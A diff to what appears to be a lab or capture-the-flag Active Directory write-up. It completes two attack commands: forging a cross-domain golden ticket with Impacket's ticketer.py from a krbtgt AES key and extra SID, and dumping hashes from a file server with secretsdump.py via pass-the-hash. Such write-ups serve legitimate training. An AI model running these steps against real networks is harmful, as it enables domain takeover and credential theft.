@@ -1403,7 +1403,7 @@ Impacket v0.14.0.dev0+20260916.40533.c38d1eeb - Copyright Fortra, LLC and its af
 The user `svc_adsync` caught my eye, it implies that the user has `DCSync` rights which would let us dump the entire DC and compromise the entire forest. With the `krbtgt` key obtained, and we decided what user we will target on the finance domain, we can forge our ticket with `ticketer.py`.
 
 ```bash
-❯ ticketer.py -domain-sid 'S-1-5-21-1048708287-1341671667-2741674007' -domain AVENFOR
+❯ ticketer.py -domain-sid 'S-1-5-21-1048708287-1341671667-2741674007' -domain AVENFORD.HSM -aesKey f1a0e42f9fe5be6783de88a99fa688f89b49d059a9253bc67bc4bde3d53c7af3 -extra-sid 'S-1-5-21-38961004-2841486220-3952997418-1131' -user-id 1109 f.begbie
 Impacket v0.14.0.dev0+20260916.40533.c38d1eeb - Copyright Fortra, LLC and its affiliated companies
 
 [*] Creating basic skeleton ticket and PAC Infos
@@ -1565,7 +1565,7 @@ evil-winrm-py PS C:\Users\Administrator>
 The last machine to compromise is the `FIN-FS01` machine to read confidential documents from there, we can dump the local admin hash with `secretsdump.py`.
 
 ```bash
-❯ secretsdump.py -hashes :5d68aa7371e0f1221975bba49c7318bc 'finance.avenford.hsm/Admi
+❯ secretsdump.py -hashes :5d68aa7371e0f1221975bba49c7318bc 'finance.avenford.hsm/Administrator@10.0.3.4'
 Impacket v0.14.0.dev0+20260916.40533.c38d1eeb - Copyright Fortra, LLC and its affiliated companies
 
 [*] Service RemoteRegistry is in stopped state
